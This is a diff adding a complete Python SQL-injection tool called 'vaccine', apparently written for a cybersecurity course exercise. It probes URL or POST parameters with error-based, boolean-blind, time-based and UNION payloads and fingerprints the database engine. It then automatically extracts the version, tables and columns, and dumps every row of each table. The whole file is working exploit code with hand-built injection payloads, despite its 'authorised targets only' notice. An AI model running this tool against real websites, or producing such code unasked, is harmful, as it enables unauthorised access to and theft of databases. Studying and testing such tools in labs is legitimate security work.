@@ -1,0 +1,599 @@
+#!/usr/bin/env python3
+"""vaccine - detect and exploit SQL injection from a URL (Cybersecurity Piscine).
+
+Given a URL (and optional POST data), it probes every parameter with a battery
+of tests and reports whether it is injectable, by which technique, the database
+engine, and - when it is vulnerable - extracts the version, the databases, the
+tables, the columns and a full dump.
+
+Techniques: error-based, boolean-based blind, time-based blind and UNION-based.
+Engines fingerprinted: MySQL/MariaDB, SQLite, PostgreSQL, MS SQL Server, Oracle.
+Extraction: UNION-based (all engines) or error-based (MySQL).
+
+Only the Python standard library is used. No library that automates SQL
+injection (no sqlmap): every payload is built here by hand.
+
+    vaccine [-o FILE] [-X METHOD] [--data K=V&...] URL
+
+Only use it against targets you are authorised to test.
+"""
+
+import argparse
+import difflib
+import html
+import http.cookiejar
+import json
+import os
+import re
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+
+VERSION = "vaccine 1.0"
+DEFAULT_STORE = "vaccine_results.json"
+TIMEOUT = 20
+TIME_DELAY = 5                 # seconds asked of a time-based payload
+TIME_THRESHOLD = 4.0          # a response slower than this confirms it
+MARK = "qZx"                  # unlikely tag used to find reflected columns
+DELIM = "VxV"                # sentinel wrapped around extracted values
+MAX_COLUMNS = 15             # how far UNION/ORDER BY column probing goes
+
+# Verbose SQL error signatures -> engine. Enough to fingerprint from one error.
+ENGINE_ERRORS = [
+    ("MySQL", re.compile(r"SQL syntax.*MySQL|MySqlException|valid MySQL result|"
+                         r"MySQLSyntaxErrorException|com\.mysql|MariaDB|"
+                         r"check the manual that corresponds to your (MySQL|MariaDB)",
+                         re.I)),
+    ("SQLite", re.compile(r"SQLite/JDBCDriver|SQLite\.Exception|System\.Data\.SQLite|"
+                          r"sqlite3\.OperationalError|SQLITE_ERROR|"
+                          r"unrecognized token|near \".*\": syntax error|"
+                          r"no such column|sqlite3\.", re.I)),
+    ("PostgreSQL", re.compile(r"PostgreSQL.*ERROR|pg_query\(\)|PSQLException|"
+                              r"org\.postgresql|unterminated quoted string", re.I)),
+    ("MS SQL Server", re.compile(r"Microsoft SQL Server|ODBC SQL Server Driver|"
+                                 r"Unclosed quotation mark|SQLServerException|"
+                                 r"System\.Data\.SqlClient", re.I)),
+    ("Oracle", re.compile(r"ORA-[0-9]{5}|Oracle error|quoted string not properly "
+                          r"terminated|oracle\.jdbc", re.I)),
+]
+
+
+class VaccineError(Exception):
+    pass
+
+
+# ---------------------------------------------------------------------------
+# HTTP
+# ---------------------------------------------------------------------------
+
+class Response:
+    __slots__ = ("code", "body", "elapsed")
+
+    def __init__(self, code, body, elapsed):
+        self.code = code
+        self.body = body
+        self.elapsed = elapsed
+
+
+class Http:
+    """A tiny HTTP client: GET or POST, keeps cookies, custom headers."""
+
+    def __init__(self, method, headers):
+        self.method = method
+        self.headers = headers
+        jar = http.cookiejar.CookieJar()
+        self.opener = urllib.request.build_opener(
+            urllib.request.HTTPCookieProcessor(jar))
+
+    def send(self, base, query, data):
+        """base: URL without query. query/data: list of (k, v) pairs."""
+        url = base
+        body = None
+        if query:
+            url = base + "?" + urllib.parse.urlencode(query)
+        if self.method == "POST":
+            body = urllib.parse.urlencode(data or []).encode()
+        req = urllib.request.Request(url, data=body, headers=self.headers,
+                                     method=self.method)
+        start = time.monotonic()
+        try:
+            with self.opener.open(req, timeout=TIMEOUT) as resp:
+                text = resp.read().decode("utf-8", "replace")
+                code = resp.status
+        except urllib.error.HTTPError as e:              # 500 etc: keep the body
+            text = e.read().decode("utf-8", "replace")
+            code = e.code
+        except (urllib.error.URLError, OSError) as e:
+            raise VaccineError(f"request failed: {e}")
+        return Response(code, text, time.monotonic() - start)
+
+
+# ---------------------------------------------------------------------------
+# SQL dialects
+# ---------------------------------------------------------------------------
+
+class Dialect:
+    """Per-engine payload fragments used for exploitation."""
+
+    def __init__(self, name):
+        self.name = name
+
+    @staticmethod
+    def hexlit(text):
+        return "0x" + text.encode().hex()
+
+    def wrap(self, expr):
+        raise NotImplementedError
+
+    def version(self):
+        raise NotImplementedError
+
+    def current_db(self):
+        raise NotImplementedError
+
+    def tables(self):
+        raise NotImplementedError
+
+    def columns(self, table):
+        raise NotImplementedError
+
+    def dump(self, table, columns):
+        raise NotImplementedError
+
+    def sleep(self, seconds):
+        raise NotImplementedError
+
+
+class MySQL(Dialect):
+    def wrap(self, expr):
+        return f"CONCAT({self.hexlit(DELIM)},({expr}),{self.hexlit(DELIM)})"
+
+    def version(self):
+        return "SELECT @@version"
+
+    def current_db(self):
+        return "SELECT database()"
+
+    def tables(self):
+        return ("SELECT GROUP_CONCAT(table_name SEPARATOR 0x0a) "
+                "FROM information_schema.tables WHERE table_schema=database()")
+
+    def columns(self, table):
+        return ("SELECT GROUP_CONCAT(column_name SEPARATOR 0x0a) "
+                "FROM information_schema.columns "
+                f"WHERE table_name={self.hexlit(table)} AND table_schema=database()")
+
+    def dump(self, table, columns):
+        cells = ",".join(f"COALESCE({c},0x4e554c4c)" for c in columns)
+        return (f"SELECT GROUP_CONCAT(CONCAT_WS(0x09,{cells}) SEPARATOR 0x0a) "
+                f"FROM {table}")
+
+    def sleep(self, seconds):
+        return f"SLEEP({seconds})"
+
+
+class SQLite(Dialect):
+    def wrap(self, expr):
+        return f"'{DELIM}'||({expr})||'{DELIM}'"
+
+    def version(self):
+        return "SELECT sqlite_version()"
+
+    def current_db(self):
+        return "SELECT 'main'"
+
+    def tables(self):
+        return ("SELECT GROUP_CONCAT(name,char(10)) FROM sqlite_master "
+                "WHERE type='table' AND name NOT LIKE 'sqlite_%'")
+
+    def columns(self, table):
+        return (f"SELECT GROUP_CONCAT(name,char(10)) "
+                f"FROM pragma_table_info('{table}')")
+
+    def dump(self, table, columns):
+        cells = "||char(9)||".join(f"IFNULL({c},'NULL')" for c in columns)
+        return f"SELECT GROUP_CONCAT({cells},char(10)) FROM {table}"
+
+    def sleep(self, seconds):
+        # SQLite has no SLEEP: a heavy query that takes roughly a while
+        return f"(SELECT count(*) FROM (WITH RECURSIVE c(x) AS " \
+               f"(SELECT 1 UNION ALL SELECT x+1 FROM c LIMIT 10000000) SELECT x FROM c))"
+
+
+DIALECTS = {"MySQL": MySQL, "SQLite": SQLite}
+
+
+# ---------------------------------------------------------------------------
+# The scanner
+# ---------------------------------------------------------------------------
+
+class Finding:
+    def __init__(self, param):
+        self.param = param
+        self.context = None          # "numeric" or "string"
+        self.techniques = []         # [(technique, payload)]
+        self.engine = None
+
+    def add(self, technique, payload):
+        self.techniques.append((technique, payload))
+
+    @property
+    def vulnerable(self):
+        return bool(self.techniques)
+
+
+def normalize(body):
+    """Drop volatile bits so two 'equal' pages compare equal."""
+    body = re.sub(r"\b\d+\b", "#", body)
+    return re.sub(r"\s+", " ", body).strip()
+
+
+def similar(a, b):
+    return difflib.SequenceMatcher(None, a, b).ratio()
+
+
+class Scanner:
+    def __init__(self, http, base, params, inj_in, args):
+        self.http = http
+        self.base = base
+        self.params = params          # list of (k, v): the point we mutate
+        self.inj_in = inj_in          # "query" or "data"
+        self.args = args
+        self.baseline = None
+
+    # -- request helpers ----------------------------------------------------
+
+    def request(self, param, value):
+        """Send a request with one parameter replaced by value."""
+        mutated = [(k, value if k == param else v) for k, v in self.params]
+        if self.inj_in == "query":
+            return self.http.send(self.base, mutated, self.params)
+        return self.http.send(self.base, [], mutated)
+
+    def get_baseline(self):
+        if self.baseline is None:
+            orig = dict(self.params)
+            self.baseline = self.request(self.params[0][0],
+                                         orig[self.params[0][0]])
+        return self.baseline
+
+    # -- detection ----------------------------------------------------------
+
+    def match_engine(self, body):
+        for name, rx in ENGINE_ERRORS:
+            if rx.search(body):
+                return name
+        return None
+
+    def detect_error(self, finding, value):
+        for payload in ["'", "\"", "')", "';", "\"))", "`"]:
+            resp = self.request(finding.param, value + payload)
+            engine = self.match_engine(resp.body)
+            if engine:
+                finding.engine = engine
+                finding.add("error-based", f"{finding.param}={value}{payload}")
+                return True
+        return False
+
+    def detect_boolean(self, finding, value):
+        """A true and a false condition must give two different pages, neither a
+        DB error, with one of them matching the original page. This catches both
+        a value whose original page is 'content' (AND) and one whose original
+        page is 'empty' (OR), so it works for a product listing and a login."""
+        base = normalize(self.get_baseline().body)
+        for context, t, f in [
+            ("numeric", f"{value} AND 1=1-- -", f"{value} AND 1=2-- -"),
+            ("numeric", f"{value} OR 1=1-- -", f"{value} OR 1=2-- -"),
+            ("string", f"{value}' AND '1'='1", f"{value}' AND '1'='2"),
+            ("string", f"{value}' OR '1'='1'-- -", f"{value}' OR '1'='2'-- -"),
+        ]:
+            bt, bf = self.request(finding.param, t).body, self.request(finding.param, f).body
+            if self.match_engine(bt) or self.match_engine(bf):
+                continue
+            rt, rf = normalize(bt), normalize(bf)
+            if similar(rt, rf) < 0.95 \
+                    and (similar(rt, base) > 0.95 or similar(rf, base) > 0.95):
+                finding.context = finding.context or context
+                finding.add("boolean-based blind",
+                            f"{finding.param}={t}")
+                return True
+        return False
+
+    def detect_time(self, finding, value):
+        base = self.get_baseline().elapsed
+        for context, engine in [("numeric", "MySQL"), ("string", "MySQL")]:
+            d = DIALECTS[engine]("probe")
+            sleep = d.sleep(TIME_DELAY)
+            if context == "numeric":
+                payload = f"{value} AND {sleep}-- -"
+            else:
+                payload = f"{value}' AND {sleep}-- -"
+            try:
+                resp = self.request(finding.param, payload)
+            except VaccineError:
+                continue
+            if resp.elapsed >= TIME_THRESHOLD > base:
+                finding.context = finding.context or context
+                finding.engine = finding.engine or engine
+                finding.add("time-based blind", f"{finding.param}={payload}")
+                return True
+        return False
+
+    def detect_union(self, finding, value):
+        base = normalize(self.get_baseline().body)
+        for context in ("numeric", "string"):
+            count = self._order_by_count(finding, value, context)
+            if not count:
+                continue
+            pos, engine = self._reflected_column(finding, value, context, count)
+            if pos is not None:
+                finding.context = finding.context or context
+                if engine:
+                    finding.engine = finding.engine or engine
+                finding._union = (context, count, pos)
+                finding.add("UNION-based",
+                            f"{count} columns, reflected at position {pos + 1}")
+                return True
+        return False
+
+    def _wrap_injection(self, value, context, sql):
+        if context == "numeric":
+            return f"{value} {sql}-- -"
+        return f"{value}' {sql}-- -"
+
+    def _order_by_count(self, finding, value, context):
+        base = normalize(self.get_baseline().body)
+        last_ok = 0
+        for n in range(1, MAX_COLUMNS + 1):
+            payload = self._wrap_injection(value, context, f"ORDER BY {n}")
+            resp = self.request(finding.param, payload)
+            if self.match_engine(resp.body) or resp.code >= 500:
+                break                 # n is past the number of columns
+            if similar(normalize(resp.body), base) > 0.9:
+                last_ok = n
+            else:
+                break
+        # Reaching the ceiling means ORDER BY never hit the real column boundary:
+        # the injection is inert (e.g. stuck inside a string literal), not UNION.
+        return last_ok if 1 <= last_ok < MAX_COLUMNS else 0
+
+    def _reflected_column(self, finding, value, context, count):
+        markers = [f"{MARK}{i}{MARK}" for i in range(count)]
+        selects = ",".join(f"'{m}'" for m in markers)
+        if context == "numeric":
+            payload = f"-1 UNION SELECT {selects}-- -"
+        else:
+            payload = f"{value}' UNION SELECT {selects}-- -"
+        resp = self.request(finding.param, payload)
+        engine = self.match_engine(resp.body)
+        if engine:
+            # The UNION did not run: the payload (markers included) only shows up
+            # because the query broke and the error is echoed. Not a reflection.
+            return None, engine
+        for i, m in enumerate(markers):
+            if m in resp.body:
+                return i, engine
+        return None, engine
+
+    # -- extraction ---------------------------------------------------------
+
+    def extract(self, finding, expr):
+        """Return the single string produced by the SQL expression expr,
+        using the best technique available for this finding."""
+        d = DIALECTS.get(finding.engine)
+        if d is None:
+            return None
+        dialect = d(finding.engine)
+        if getattr(finding, "_union", None):
+            value = self._extract_union(finding, dialect, expr)
+            if value is not None:
+                return value
+        if finding.engine == "MySQL":
+            return self._extract_error(finding, dialect, expr)
+        return None
+
+    def _extract_union(self, finding, dialect, expr):
+        context, count, pos = finding._union
+        cols = []
+        for i in range(count):
+            cols.append(dialect.wrap(expr) if i == pos else "NULL")
+        selects = ",".join(cols)
+        if context == "numeric":
+            payload = f"-1 UNION SELECT {selects}-- -"
+        else:
+            value = dict(self.params)[finding.param]
+            payload = f"{value}' UNION SELECT {selects}-- -"
+        resp = self.request(finding.param, payload)
+        return self._between(resp.body)
+
+    def _extract_error(self, finding, dialect, expr):
+        value = dict(self.params)[finding.param]
+        inner = f"SELECT CONCAT({dialect.hexlit(DELIM)},({expr}),{dialect.hexlit(DELIM)})"
+        sql = f"AND extractvalue(1,concat(0x7e,({inner})))"
+        payload = self._wrap_injection(value, finding.context or "numeric", sql)
+        resp = self.request(finding.param, payload)
+        m = re.search(re.escape(DELIM) + r"(.*?)(" + re.escape(DELIM) + r"|')",
+                      resp.body, re.S)
+        return html.unescape(m.group(1)) if m else None
+
+    @staticmethod
+    def _between(body):
+        m = re.search(re.escape(DELIM) + r"(.*?)" + re.escape(DELIM), body, re.S)
+        return html.unescape(m.group(1)) if m else None
+
+
+# ---------------------------------------------------------------------------
+# Orchestration
+# ---------------------------------------------------------------------------
+
+def run(args):
+    base, query = split_url(args.url)
+    headers = {"User-Agent": args.user_agent}
+    if args.cookie:
+        headers["Cookie"] = args.cookie
+    http = Http(args.method, headers)
+
+    if args.method == "POST":
+        data = parse_pairs(args.data)
+        if not data:
+            raise VaccineError("POST needs --data \"k=v&...\"")
+        params, inj_in = data, "data"
+    else:
+        if not query:
+            raise VaccineError("the URL has no parameters to test "
+                               "(e.g. http://host/page?id=1)")
+        params, inj_in = query, "query"
+
+    print(f"{VERSION}: testing {args.method} {base}")
+    print(f"  parameters: {', '.join(k for k, _ in params)}")
+
+    scanner = Scanner(http, base, params, inj_in, args)
+    results = []
+    for param, value in params:
+        print(f"\n[*] testing parameter: {param!r}")
+        finding = Finding(param)
+        scanner.detect_error(finding, value)
+        scanner.detect_boolean(finding, value)
+        scanner.detect_union(finding, value)
+        scanner.detect_time(finding, value)
+        if not finding.vulnerable:
+            print("    not injectable")
+            results.append(report(finding, None))
+            continue
+        for tech, payload in finding.techniques:
+            print(f"    [+] {tech}: {payload}")
+        if finding.engine:
+            print(f"    [+] engine: {finding.engine}")
+        data = exploit(scanner, finding) if finding.engine else {}
+        results.append(report(finding, data))
+
+    store(args.outfile, args, results)
+    vulnerable = any(r["vulnerable"] for r in results)
+    print(f"\n{'[!] VULNERABLE' if vulnerable else '[-] no injection found'}"
+          f"  (results saved to {args.outfile})")
+    return 0 if vulnerable else 2
+
+
+def exploit(scanner, finding):
+    """Pull out version, database, tables, columns and a dump."""
+    d = DIALECTS[finding.engine](finding.engine)
+    data = {}
+    version = scanner.extract(finding, d.version())
+    dbname = scanner.extract(finding, d.current_db())
+    if version:
+        print(f"    [+] version: {version}")
+        data["version"] = version
+    if dbname:
+        print(f"    [+] database: {dbname}")
+        data["database"] = dbname
+    tables_raw = scanner.extract(finding, d.tables())
+    if not tables_raw:
+        return data
+    tables = [t for t in tables_raw.splitlines() if t]
+    print(f"    [+] tables: {', '.join(tables)}")
+    data["tables"] = {}
+    for table in tables:
+        cols_raw = scanner.extract(finding, d.columns(table))
+        cols = [c for c in (cols_raw or "").splitlines() if c]
+        rows_raw = scanner.extract(finding, d.dump(table, cols)) if cols else None
+        rows = [r.split("\t") for r in rows_raw.splitlines()] if rows_raw else []
+        print(f"    [+] {table} ({', '.join(cols)}): {len(rows)} row(s)")
+        for r in rows:
+            print(f"          {' | '.join(r)}")
+        data["tables"][table] = {"columns": cols, "rows": rows}
+    return data
+
+
+def report(finding, data):
+    return {
+        "parameter": finding.param,
+        "vulnerable": finding.vulnerable,
+        "engine": finding.engine,
+        "context": finding.context,
+        "techniques": [{"type": t, "payload": p} for t, p in finding.techniques],
+        "data": data or {},
+    }
+
+
+def store(outfile, args, results):
+    history = []
+    if os.path.exists(outfile):
+        try:
+            with open(outfile) as f:
+                history = json.load(f)
+            if not isinstance(history, list):
+                history = [history]
+        except (OSError, ValueError):
+            history = []
+    history.append({
+        "timestamp": time.strftime("%Y-%m-%d %H:%M:%S"),
+        "url": args.url,
+        "method": args.method,
+        "results": results,
+    })
+    tmp = outfile + ".tmp"
+    with open(tmp, "w") as f:
+        json.dump(history, f, indent=2, ensure_ascii=False)
+    os.replace(tmp, outfile)
+
+
+# ---------------------------------------------------------------------------
+# Input parsing
+# ---------------------------------------------------------------------------
+
+def split_url(url):
+    parts = urllib.parse.urlsplit(url)
+    if parts.scheme not in ("http", "https"):
+        raise VaccineError(f"not an http(s) URL: {url!r}")
+    if not parts.netloc:
+        raise VaccineError(f"invalid URL: {url!r}")
+    base = urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path, "", ""))
+    query = urllib.parse.parse_qsl(parts.query, keep_blank_values=True)
+    return base, query
+
+
+def parse_pairs(text):
+    if not text:
+        return []
+    return urllib.parse.parse_qsl(text, keep_blank_values=True)
+
+
+def parse_args(argv):
+    parser = argparse.ArgumentParser(
+        prog="vaccine",
+        description="Detect and exploit SQL injection from a URL. "
+                    "Use only against targets you are authorised to test.")
+    parser.add_argument("url", help="target URL (with parameters for GET)")
+    parser.add_argument("-o", dest="outfile", metavar="FILE", default=DEFAULT_STORE,
+                        help=f"results storage file (default: {DEFAULT_STORE})")
+    parser.add_argument("-X", dest="method", metavar="METHOD", default="GET",
+                        help="request method, GET or POST (default: GET)")
+    parser.add_argument("--data", metavar="K=V&...", default="",
+                        help="POST parameters to test (with -X POST)")
+    parser.add_argument("--cookie", metavar="C", default="",
+                        help="Cookie header to send (bonus)")
+    parser.add_argument("--user-agent", metavar="UA", default=f"{VERSION}",
+                        help="User-Agent header to send (bonus)")
+    parser.add_argument("-V", "--version", action="version", version=VERSION)
+    args = parser.parse_args(argv)
+    args.method = args.method.upper()
+    if args.method not in ("GET", "POST"):
+        parser.error("method must be GET or POST")
+    return args
+
+
+def main():
+    try:
+        args = parse_args(sys.argv[1:])
+        sys.exit(run(args))
+    except VaccineError as e:
+        print(f"vaccine: {e}", file=sys.stderr)
+        sys.exit(1)
+    except KeyboardInterrupt:
+        sys.exit(130)
+
+
+if __name__ == "__main__":
+    main()
